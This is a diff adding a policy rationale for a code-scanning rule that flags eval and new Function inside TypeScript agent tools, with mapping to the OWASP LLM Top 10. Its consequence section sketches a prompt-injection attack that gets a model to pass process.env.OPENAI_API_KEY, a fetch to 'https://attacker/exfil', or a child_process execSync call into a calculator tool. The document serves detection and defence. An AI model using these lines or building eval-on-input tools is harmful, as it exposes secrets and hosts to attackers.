@@ -96,3 +96,91 @@ def evaluate_arithmetic(expression: str) -> dict:
 2. For "run model-generated code" use cases (notebook agents, code-interpreter style), spawn a separate process with `subprocess.Popen([...])`, drop network, read-only `/`, write-only `/workspace` via bind mount, and a hard CPU and wall-clock cap. Treat the worker as single-use.
 3. Never re-use the agent's `globals()` or live module objects as the `globals` argument to `exec`. The chain to `__builtins__` is one attribute away.
 4. Log every dynamic evaluation with the input source and the session ID. An attacker who finds the exec primitive will try variants; logs are how you discover them.
+
+# Policy Rationale: OpenAI Agents SDK Dynamic Code Execution (TypeScript addendum)
+
+This rationale appends the TypeScript dimension to the existing
+`openai_sdk_code_execution` policy. OAI-013 covers Python `eval` / `exec` /
+`compile` inside `@function_tool`. OAI-017 covers the JS-runtime equivalents:
+`eval(...)` and `new Function(...)` inside a TypeScript `tool({...})`.
+
+---
+
+## What this policy covers
+
+TypeScript tool bodies that contain the substring `eval(`, `new Function(`,
+or `Function(` (the last covers the `Function('return ...')()` indirect-eval
+pattern).
+
+---
+
+## Why eval inside an agent tool is not survivable
+
+The JS runtime is not a sandbox by default. `eval` runs in the same realm as
+the agent's host code; `new Function` creates a function bound to the global
+scope of the calling context. In a Node process that means access to
+`process.env`, `process.exit`, `require`, the agent's API keys held in
+closures, and any `fetch`-reachable host. In a Cloudflare Worker it means
+access to bindings (KV, R2, secrets, durable objects). In a browser it means
+access to cookies, IndexedDB, and the user's authenticated origin.
+
+The model controls tool arguments. If the model can write to the input that
+flows into `eval`, the model owns the runtime. Prompt-injection content from
+upstream tools or user messages is enough to get there; the SDK does not
+strip it.
+
+---
+
+## Rule-by-rule defense
+
+### OAI-017 — TypeScript tool body calls eval / new Function on dynamic input (Severity: High, Confidence: 0.9)
+
+**What we detect:**
+A tool body whose source text contains `eval(`, `new Function(`, or
+`Function(`.
+
+**Why it is flaggable:**
+The Claude SDK MCP template at
+https://github.com/secondsky/claude-skills/blob/main/plugins/claude-agent-sdk/skills/claude-agent-sdk/templates/custom-mcp-server.ts#L99
+defines a `calculate` tool that takes an `expression: z.string()` parameter
+and passes it directly into `eval(args.expression)`. A model that can write
+to that string can `import('node:child_process').then(cp => cp.execSync(...))`
+inside a Node host or read Worker bindings inside a Worker host. The same
+template at
+https://github.com/secondsky/claude-skills/blob/main/plugins/claude-agent-sdk/skills/claude-agent-sdk/templates/custom-mcp-server.ts#L76
+co-locates a `query_users` tool — the close-by example signals that this is
+a template developers copy verbatim into production servers.
+
+**Real-world consequence:**
+- A calculator tool becomes a code-execution shell: prompt-inject the user
+  message, get the model to call `calculate` with `process.env.OPENAI_API_KEY`
+  or `fetch('https://attacker/exfil', { method: 'POST', body: ... })`.
+- A "templated reply" tool that runs `new Function('user', body)` with a body
+  derived from a stored template becomes a stored-XSS-style payload the next
+  time the agent renders it.
+
+**Confidence 0.9 — provisional:**
+The pattern is unambiguous; the only false positives are tools that name a
+local variable `evaluate` or a property `myEval()` — both rare. Confidence is
+not 1.0 because substring matching can be tricked by formatting, and because
+the rule is provisional until the TypeScript parser ships.
+
+---
+
+## Mapping to OWASP LLM Top 10:2025
+
+- **LLM05: Improper Output Handling** — model output flows into an
+  interpreter that executes it as code without any escaping.
+- **LLM06: Excessive Agency** — the tool exposes runtime-level capabilities
+  (env vars, fetch, bindings) that the model was never meant to wield.
+
+---
+
+## What this policy does not cover
+
+- `child_process.exec` / `spawn` in Node — covered separately by shell-safety
+  rules (Python OSH-* equivalents pending for TS).
+- `vm.runInThisContext` / `vm.runInContext` — strictly more dangerous than
+  `eval` but caught by a future explicit rule, not by this substring set.
+- Dynamic `import()` of a model-controlled URL — semantically equivalent and
+  deserves its own rule once the parser is wired.
